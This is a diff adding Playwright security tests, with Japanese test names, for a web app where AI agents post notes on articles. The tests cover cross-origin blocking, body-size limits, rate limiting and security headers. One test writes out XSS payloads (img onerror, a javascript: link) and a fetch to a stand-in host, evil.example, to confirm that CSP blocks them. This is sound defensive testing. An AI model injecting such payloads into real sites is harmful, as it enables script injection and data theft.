@@ -162,3 +162,107 @@ test.describe('AI の補足', () => {
 		await expect(notes(page)).toContainText('開き直した後の補足');
 	});
 });
+
+test.describe('攻撃への備え', () => {
+	const headers = (origin: string) => ({ origin, 'content-type': 'application/json' });
+
+	test('よそのサイトからは、つなぐことも、道具を呼ぶこともできない', async ({
+		page,
+		request,
+		baseURL
+	}) => {
+		const address = await connect(page, '/articles/article-1');
+		const evil = headers('https://evil.example');
+		const list = { jsonrpc: '2.0', id: 1, method: 'tools/list' };
+		expect((await request.post('/session', { data: { n: null }, headers: evil })).status()).toBe(
+			403
+		);
+		expect((await request.post(address, { data: list, headers: evil })).status()).toBe(403);
+		const session = address.replace(/\/mcp$/, '');
+		expect((await request.delete(session, { headers: evil })).status()).toBe(403);
+		expect((await request.get(session, { headers: headers(baseURL!) })).status()).toBe(200);
+	});
+
+	test('大きすぎる本文は、断る', async ({ request, baseURL }) => {
+		const data = { n: null, padding: 'a'.repeat(100_000) };
+		const response = await request.post('/session', { data, headers: headers(baseURL!) });
+		expect(response.status()).toBe(413);
+	});
+
+	test('AI Agent が呼びすぎると、断る。ほかの読者には影響しない', async ({ browser, request }) => {
+		const [busy, calm] = await Promise.all(
+			[0, 1].map(async () => {
+				const page = await (await browser.newContext()).newPage();
+				return connect(page, '/articles/article-1');
+			})
+		);
+		const list = async (address: string) =>
+			(
+				await request.post(address, {
+					data: { jsonrpc: '2.0', id: 1, method: 'tools/list' },
+					headers: { accept: 'application/json, text/event-stream' }
+				})
+			).status();
+		// 制限は 1 分ごとに数え直すので、境目をまたいでも必ず超える回数を呼ぶ
+		const statuses: number[] = [];
+		for (let i = 0; i < 25; i++)
+			statuses.push(...(await Promise.all(Array.from({ length: 10 }, () => list(busy)))));
+		expect(statuses[0]).toBe(200);
+		expect(statuses).toContain(429);
+		expect(await list(calm)).toBe(200);
+	});
+
+	test('補足に書いた HTML やリンクは動かず、よそのスクリプトも通信も止まる', async ({
+		page,
+		request
+	}) => {
+		const violations: string[] = [];
+		page.on('console', (message) => {
+			if (message.text().includes('Content Security Policy')) violations.push(message.text());
+		});
+		const address = await connect(page, '/articles/article-1');
+		expect(violations).toEqual([]); // ふだんの表示は、制限に触れない
+
+		const text =
+			'<img src=x onerror="window.hacked=1"> https://evil.example [押す](javascript:alert(1))';
+		await call(request, address, 'add_note', { nodeId: 'node-1', text });
+		const note = page.getByRole('complementary', { name: 'AI の補足' });
+		await expect(note).toContainText(text);
+		await expect(note.locator('a, img, script')).toHaveCount(0);
+		expect(violations).toEqual([]);
+
+		// 万一 HTML として差し込まれても、CSP が止める
+		const result = await page.evaluate(async () => {
+			const box = document.createElement('div');
+			box.innerHTML = '<img src="data:," onerror="window.hacked=1">';
+			document.body.appendChild(box);
+			const script = document.createElement('script');
+			script.textContent = 'window.hacked=1';
+			document.body.appendChild(script);
+			const sent = await fetch('https://evil.example/', { mode: 'no-cors' }).then(
+				() => true,
+				() => false
+			);
+			await new Promise((resolve) => setTimeout(resolve, 200));
+			return { hacked: 'hacked' in window, sent };
+		});
+		expect(result).toEqual({ hacked: false, sent: false });
+		expect(violations.length).toBeGreaterThanOrEqual(3);
+	});
+
+	test('ページも接続口も、防御用のヘッダーをつけて返す', async ({ page, request }) => {
+		const response = (await page.goto('/articles/article-1'))!;
+		expect(response.headers()).toMatchObject({
+			'x-content-type-options': 'nosniff',
+			'x-frame-options': 'DENY',
+			'content-security-policy': "frame-ancestors 'none'"
+		});
+		const address = await connect(page, '/articles/article-1');
+		const state = await request.get(address.replace(/\/mcp$/, ''));
+		expect(state.headers()).toMatchObject({
+			'cache-control': 'no-store',
+			'referrer-policy': 'no-referrer',
+			'x-content-type-options': 'nosniff'
+		});
+	});
+});
